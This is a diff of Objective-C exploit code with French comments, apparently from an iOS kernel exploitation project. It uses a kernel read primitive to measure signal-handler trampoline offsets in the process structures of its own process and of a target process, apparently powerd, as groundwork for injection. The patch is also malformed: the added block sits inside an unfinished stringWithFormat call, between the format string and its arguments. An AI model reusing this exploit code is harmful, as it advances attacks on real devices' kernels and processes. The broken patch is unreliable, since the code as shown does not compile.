@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v220): test decisif, trampoline = abort ===== 
+        // ===== S39 (v221): mesure de l'offset de ps_trampact sur notre appareil =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2292,6 +2292,54 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             b1bOps += 6;
             [self writeRunLog:[NSString stringWithFormat:
                 @"S39_TARGET pid=%d ok=%d proc=%#llx inject=%d ops=%d",
+            // v221 : mesurer l'offset de ps_trampact sur notre appareil.
+            // Il vient du fork (kRSSigactsTramp = 0x100), qui vise un autre
+            // kernel, et n'a jamais ete mesure ici.  On compare nos propres
+            // champs a ceux de la cible.
+            if (ok && dp && safe(dp)) {
+                uint64_t mine[4] = {0, 0, 0, 0};
+                uint64_t theirs[4] = {0, 0, 0, 0};
+                uint64_t offs[4] = {
+                    p + 0x190 + 31 * 8,
+                    p + 0x190 + 0x100 + 31 * 8,
+                    p + 0x190 + 15 * 8,
+                    p + 0x190 + 0x100 + 15 * 8};
+                uint64_t offsT[4] = {
+                    dp + 0x190 + 31 * 8,
+                    dp + 0x190 + 0x100 + 31 * 8,
+                    dp + 0x190 + 15 * 8,
+                    dp + 0x190 + 0x100 + 15 * 8};
+                for (int q = 0; q < 4; q++) {
+                    rK(offs[q], &mine[q], 8);
+                    rK(offsT[q], &theirs[q], 8);
+                    b1bOps += 2;
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S39_SIGACT31 notre=%#llx cible=%#llx",
+                    mine[0], theirs[0]]];
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S39_TRAMP31 notre=%#llx cible=%#llx",
+                    mine[1], theirs[1]]];
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S39_SIGACT15 notre=%#llx cible=%#llx",
+                    mine[2], theirs[2]]];
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S39_TRAMP15 notre=%#llx cible=%#llx",
+                    mine[3], theirs[3]]];
+                // balayage : ou sont les valeurs non nulles dans nos 0x200
+                // premiers octets de p_sigacts ?
+                {
+                    uint64_t v = 0;
+                    for (uint32_t off = 0; off < 0x200; off += 8) {
+                        if (rK(p + 0x190 + off, &v, 8) != KRWStatusOK) break;
+                        b1bOps++;
+                        if (v != 0) {
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S39_SCAN off=%#x val=%#llx", off, v]];
+                        }
+                    }
+                }
+            }
                 targetPid, ok, dp, inject, b1bOps]];
 
             if (ok && dp && safe(dp)) {
